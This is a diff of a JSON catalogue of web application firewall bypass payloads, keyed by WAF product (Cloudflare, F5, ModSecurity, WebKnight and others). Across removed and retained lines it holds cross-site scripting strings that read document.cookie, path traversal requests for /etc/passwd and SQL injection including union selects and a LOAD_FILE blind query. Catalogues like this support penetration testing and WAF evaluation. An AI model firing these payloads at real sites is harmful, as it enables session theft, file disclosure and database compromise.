@@ -18,11 +18,6 @@
    "<a href=j%0Aa%0Av%0Aa%0As%0Ac%0Ar%0Ai%0Ap%0At:open()>clickhere"
   ]
  },
- "Citrix NetScaler": {
-  "xss": [
-   "http://host/ws/generic_api_call.pl?function=statns&standalone=%3c/script%3e%3cscript%3ealert(document.cookie)%3c/script%3e%3cscript%3e"
-  ]
- },
  "Cloudflare": {
   "xss": [
    "<svg onx=() onload=(confirm)(1)>",
@@ -70,7 +65,6 @@
    "<bleh/ondragstart=&Tab;parent&Tab;['open']&Tab;&lpar;&rpar;%20draggable=True>dragme",
    "<a69/onclick=[1].findIndex(alert)>click",
    "/search?q=%3Cimg%20src=%22WTF%22%20onError=alert(/0wn3d/.source)%20/%3E",
-   "<img src=\"WTF\" onError=\"{var",
    "/?&idPais=3&clave=%3Cimg%20src=%22WTF%22%20onError=%22{"
   ]
  },
@@ -90,19 +84,7 @@
   "xss": [
    "<div contextmenu=\"xss\">Right-Click Here<menu id=\"xss\" onshow=\"[DATA]\">",
    "<div contextmenu=\"xss\">Right-Click Here<menu id=\"xss\" onshow=\"prom%25%32%33%25%32%36x70;t(1)\">",
-   "<div contextmenu=\"xss\">Right-Click Here<menu id=\"xss\"onshow=\"prom%25%32%33%25%32%36x70;t(1)“>",
-   "https://host/dms/policy/rep_request.php?report_type=%22%3E%3Cbody+onload=alert(%26quot%3BXSS%26quot%3B)%3E%3Cfoo+"
-  ],
-  "lfi": [
-   "/tmui/Control/jspmap/tmui/system/archive/properties.jsp?&name=../../../../../etc/passwd",
-   "_form_holder_opener_=&handler=%2Ftmui%2Fsystem%2Farchive%2Fproperties&handler_before=%2Ftmui%2Fsystem%2Farchive%2Fproperties&showObjList=&showObjList_before=&hideObjList=&hideObjList_before=&enableObjList=&enableObjList_before=&disableObjList=&disableObjList_before=&_bufvalue=icHjvahr354NZKtgQXl5yh2b&_bufvalue_before=icHjvahr354NZKtgQXl5yh2b&_bufvalue_validation=NO_VALIDATION&com.f5.util.LinkedAdd.action_override=%2Ftmui%2Fsystem%2Farchive%2Fproperties&com.f5.util.LinkedAdd.action_override_before=%2Ftmui%2Fsystem%2Farchive%2Fproperties&linked_add_id=&linked_add_id_before=&name=..%2F..%2F..%2F..%2F..%2Fetc%2Fpasswd&name_before=..%2F..%2F..%2F..%2F..%2Fetc%2Fpasswd&form_page=%2Ftmui%2Fsystem%2Farchive%2Fproperties.jsp%3F&form_page_before=%2Ftmui%2Fsystem%2Farchive%2Fproperties.jsp%3F&download_before=Download%3A+..%2F..%2F..%2F..%2F..%2Fetc%2Fpasswd&restore_before=Restore&delete=Delete&delete_before=Delete"
-  ]
- },
- "F5 FirePass": {
-  "sqli": [
-   "state=%2527+and+",
-   "(case+when+SUBSTRING(LOAD_FILE(%2527/etc/passwd%2527),1,1)=char(114)+then+",
-   "BENCHMARK(40000000,ENCODE(%2527hello%2527,%2527batman%2527))+else+0+end)=0+--+"
+   "<div contextmenu=\"xss\">Right-Click Here<menu id=\"xss\"onshow=\"prom%25%32%33%25%32%36x70;t(1)“>"
   ]
  },
  "ModSecurity": {
@@ -158,8 +140,6 @@
  },
  "Profense": {
   "xss": [
-   "https://host:2000/proxy.html?action=manage&main=log&show=deny_log&proxy=>\"<script>alert(document.cookie)</script>",
-   "%3CEvil%20script%20goes%20here%3E=%0AByPass",
    "%3Cscript%3Ealert(document.cookie)%3C/script%20ByPass%3E"
   ]
  },
@@ -187,22 +167,6 @@
    "<a/href=\"javascript%0A%0D:alert()>clickme"
   ]
  },
- "URLScan": {
-  "sqli": [
-   "http://host.com/test.asp?file=.%./bla.txt"
-  ]
- },
- "WebARX": {
-  "xss": [
-   "http://host.com/?vulnparam=<script>alert()</script>&ithemes-sync-request"
-  ],
-  "lfi": [
-   "http://host.com/?vulnparam=../../../../../etc/passwd&ithemes-sync-request"
-  ],
-  "sqli": [
-   "http://host.com/?vulnparam=1%20unionselect%20@@version,2--&ithemes-sync-request"
-  ]
- },
  "WebKnight": {
   "sqli": [
    "0 union(select 1,username,password from(users))",
@@ -219,7 +183,6 @@
    "<a href=javas&#99;ript:alert(1)>",
    "<a href=&#01javascript:alert(1)>",
    "<a/**/href=j%0Aa%0Av%0Aa%0As%0Ac%0Ar%0Ai%0Ap%0At&colon;/**/alert()/**/>click",
-   "http://websecurity.com.ua</title>",
    "<meter onmouseover=\"alert(1)\"",
    "'\">><div><meter onmouseover=\"alert(1)\"</div>\""
   ]
